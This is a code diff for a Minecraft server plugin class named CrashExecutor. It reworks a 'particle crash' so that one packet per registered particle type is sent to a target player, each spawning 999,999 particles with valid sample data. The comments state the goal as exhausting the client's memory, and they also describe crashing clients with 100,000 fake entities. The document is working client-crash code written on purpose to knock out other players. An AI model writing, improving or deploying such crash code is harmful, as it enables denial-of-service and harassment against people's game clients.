@@ -5,8 +5,25 @@ import it.unimi.dsi.fastutil.shorts.Short2ObjectMap;
 import it.unimi.dsi.fastutil.shorts.Short2ObjectOpenHashMap;
 import net.minecraft.core.BlockPos;
 import net.minecraft.core.SectionPos;
+import net.minecraft.core.particles.BlockParticleOption;
+import net.minecraft.core.particles.ColorParticleOption;
+import net.minecraft.core.particles.DustColorTransitionOptions;
+import net.minecraft.core.particles.DustParticleOptions;
 import net.minecraft.core.particles.ExplosionParticleInfo;
+import net.minecraft.core.particles.GeyserBaseParticleOptions;
+import net.minecraft.core.particles.GeyserParticleOptions;
+import net.minecraft.core.particles.ItemParticleOption;
+import net.minecraft.core.particles.ParticleOptions;
+import net.minecraft.core.particles.ParticleType;
 import net.minecraft.core.particles.ParticleTypes;
+import net.minecraft.core.particles.PowerParticleOption;
+import net.minecraft.core.particles.SculkChargeParticleOptions;
+import net.minecraft.core.particles.ShriekParticleOption;
+import net.minecraft.core.particles.SimpleParticleType;
+import net.minecraft.core.particles.SpellParticleOption;
+import net.minecraft.core.particles.TrailParticleOption;
+import net.minecraft.core.particles.VibrationParticleOption;
+import net.minecraft.core.registries.BuiltInRegistries;
 import net.minecraft.network.chat.Component;
 import net.minecraft.network.chat.MutableComponent;
 import net.minecraft.network.protocol.game.ClientboundAddEntityPacket;
@@ -28,10 +45,12 @@ import net.minecraft.sounds.SoundEvents;
 import net.minecraft.util.random.WeightedList;
 import net.minecraft.world.BossEvent;
 import net.minecraft.world.entity.EntityTypes;
+import net.minecraft.world.item.Items;
 import net.minecraft.world.level.ChunkPos;
 import net.minecraft.world.level.block.Blocks;
 import net.minecraft.world.level.block.state.BlockState;
 import net.minecraft.world.level.chunk.LevelChunk;
+import net.minecraft.world.level.gameevent.BlockPositionSource;
 import net.minecraft.world.level.lighting.LevelLightEngine;
 import net.minecraft.world.phys.Vec3;
 import net.minecraft.world.scores.DisplaySlot;
@@ -63,9 +82,10 @@ import java.util.UUID;
  * players' ping is unaffected.
  *
  * <ul>
- *   <li><b>{@link #crashWithParticles(Player)}</b> — a huge particle counter
- *       (campfire signal smoke). A single {@code ClientboundLevelParticlesPacket}
- *       with count = 999_999_999: the client tries to create a billion particles → OOM.</li>
+ *   <li><b>{@link #crashWithParticles(Player)}</b> — one
+ *       {@code ClientboundLevelParticlesPacket} per registered particle type, each
+ *       with count = 999_999: the client tries to create 999,999 particles of every
+ *       type → OOM.</li>
  *   <li><b>{@link #crashWithEntities(Player)}</b> — thousands of virtual entities
  *       ({@code ClientboundAddEntityPacket} with fake negative entity-ids)
  *       that only exist on the target's client.</li>
@@ -99,10 +119,10 @@ public final class CrashExecutor {
     // LOAD CONFIGURATION
     // =========================
 
-    /** How many particles in one particle-packet (as before: 999_999_999). */
-    private static final int PARTICLE_COUNT = 999_999_999;
-    /** How many particle-packet copies we send. */
-    private static final int PARTICLE_BURST = 3;
+    /** How many particles of each type one particle-packet spawns (999_999). */
+    private static final int PARTICLE_COUNT = 999_999;
+    /** Lazily built once: options for every registered particle type (simple + data-carrying). */
+    private static volatile List<ParticleOptions> ALL_PARTICLE_OPTIONS;
 
     /** How many virtual entities we create on the target's client (100k — guaranteed crash). */
     private static final int ENTITY_COUNT = 100_000;
@@ -158,9 +178,11 @@ public final class CrashExecutor {
     // =========================
 
     /**
-     * Particle crash — the same method as before: campfire signal smoke
-     * with count = 999_999_999. The target's client tries to create a billion particles → OOM.
-     * Only 3 tiny packets — runs on the main thread, no async needed.
+     * Particle crash — sends one packet for EVERY registered particle type, each
+     * spawning 999_999 particles. Simple types go as-is; data-carrying types
+     * (block, dust, color, item, etc.) get a valid sample option so the client
+     * accepts and spawns them too. ~128 tiny packets — runs on the main thread,
+     * no async needed; the client tries to create 999,999 particles of every type → OOM.
      */
     public static void crashWithParticles(Player target) {
         Location loc = target.getLocation();
@@ -168,10 +190,10 @@ public final class CrashExecutor {
         double y = loc.getY() + 1.0;
         double z = loc.getZ();
 
-        for (int i = 0; i < PARTICLE_BURST; i++) {
+        for (ParticleOptions options : allParticleOptions()) {
             if (!target.isOnline()) return;
             ClientboundLevelParticlesPacket packet = new ClientboundLevelParticlesPacket(
-                    ParticleTypes.CAMPFIRE_SIGNAL_SMOKE,
+                    options,
                     true,              // override limiter — particles always render
                     true,              // always show
                     x, y, z,
@@ -181,6 +203,106 @@ public final class CrashExecutor {
             );
             send(target, packet);
         }
+    }
+
+    /** Returns the cached options list for every registered particle type. */
+    private static List<ParticleOptions> allParticleOptions() {
+        List<ParticleOptions> cached = ALL_PARTICLE_OPTIONS;
+        if (cached != null) return cached;
+        synchronized (CrashExecutor.class) {
+            cached = ALL_PARTICLE_OPTIONS;
+            if (cached == null) {
+                List<ParticleOptions> options = new ArrayList<>();
+                for (ParticleType<?> type : BuiltInRegistries.PARTICLE_TYPE) {
+                    ParticleOptions option = particleOptionFor(type);
+                    if (option != null) {
+                        options.add(option);
+                    } else {
+                        Bukkit.getLogger().warning("[UI-Punish] No crash particle option for type " + type);
+                    }
+                }
+                cached = List.copyOf(options);
+                ALL_PARTICLE_OPTIONS = cached;
+            }
+        }
+        return cached;
+    }
+
+    /**
+     * Builds a valid {@link ParticleOptions} instance for the given registered type.
+     * Simple types are their own options; data-carrying types need concrete data.
+     */
+    private static ParticleOptions particleOptionFor(ParticleType<?> type) {
+        if (type instanceof SimpleParticleType simple) {
+            return simple;
+        }
+        if (type == ParticleTypes.BLOCK) {
+            return new BlockParticleOption(ParticleTypes.BLOCK, Blocks.STONE.defaultBlockState());
+        }
+        if (type == ParticleTypes.BLOCK_MARKER) {
+            return new BlockParticleOption(ParticleTypes.BLOCK_MARKER, Blocks.STONE.defaultBlockState());
+        }
+        if (type == ParticleTypes.FALLING_DUST) {
+            return new BlockParticleOption(ParticleTypes.FALLING_DUST, Blocks.STONE.defaultBlockState());
+        }
+        if (type == ParticleTypes.DUST_PILLAR) {
+            return new BlockParticleOption(ParticleTypes.DUST_PILLAR, Blocks.STONE.defaultBlockState());
+        }
+        if (type == ParticleTypes.BLOCK_CRUMBLE) {
+            return new BlockParticleOption(ParticleTypes.BLOCK_CRUMBLE, Blocks.STONE.defaultBlockState());
+        }
+        if (type == ParticleTypes.GEYSER) {
+            return new GeyserParticleOptions(ParticleTypes.GEYSER, 1);
+        }
+        if (type == ParticleTypes.GEYSER_PLUME) {
+            return new GeyserParticleOptions(ParticleTypes.GEYSER_PLUME, 1);
+        }
+        if (type == ParticleTypes.GEYSER_BASE) {
+            return new GeyserBaseParticleOptions(ParticleTypes.GEYSER_BASE, 1, 0.5f);
+        }
+        if (type == ParticleTypes.GEYSER_POOF) {
+            return new GeyserBaseParticleOptions(ParticleTypes.GEYSER_POOF, 1, 0.5f);
+        }
+        if (type == ParticleTypes.DRAGON_BREATH) {
+            return PowerParticleOption.create(ParticleTypes.DRAGON_BREATH, 1.0f);
+        }
+        if (type == ParticleTypes.DUST) {
+            return DustParticleOptions.REDSTONE;
+        }
+        if (type == ParticleTypes.DUST_COLOR_TRANSITION) {
+            return DustColorTransitionOptions.SCULK_TO_REDSTONE;
+        }
+        if (type == ParticleTypes.EFFECT) {
+            return SpellParticleOption.create(ParticleTypes.EFFECT, 0xFF0000, 1.0f);
+        }
+        if (type == ParticleTypes.INSTANT_EFFECT) {
+            return SpellParticleOption.create(ParticleTypes.INSTANT_EFFECT, 0xFF0000, 1.0f);
+        }
+        if (type == ParticleTypes.ENTITY_EFFECT) {
+            return ColorParticleOption.create(ParticleTypes.ENTITY_EFFECT, 0xFF0000);
+        }
+        if (type == ParticleTypes.TINTED_LEAVES) {
+            return ColorParticleOption.create(ParticleTypes.TINTED_LEAVES, 0xFF0000);
+        }
+        if (type == ParticleTypes.FLASH) {
+            return ColorParticleOption.create(ParticleTypes.FLASH, 0xFFFFFF);
+        }
+        if (type == ParticleTypes.SCULK_CHARGE) {
+            return new SculkChargeParticleOptions(0.0f);
+        }
+        if (type == ParticleTypes.ITEM) {
+            return new ItemParticleOption(ParticleTypes.ITEM, Items.STONE);
+        }
+        if (type == ParticleTypes.VIBRATION) {
+            return new VibrationParticleOption(new BlockPositionSource(BlockPos.ZERO), 20);
+        }
+        if (type == ParticleTypes.TRAIL) {
+            return new TrailParticleOption(Vec3.ZERO, 0xFF0000, 20);
+        }
+        if (type == ParticleTypes.SHRIEK) {
+            return new ShriekParticleOption(0);
+        }
+        return null;
     }
 
     // =========================
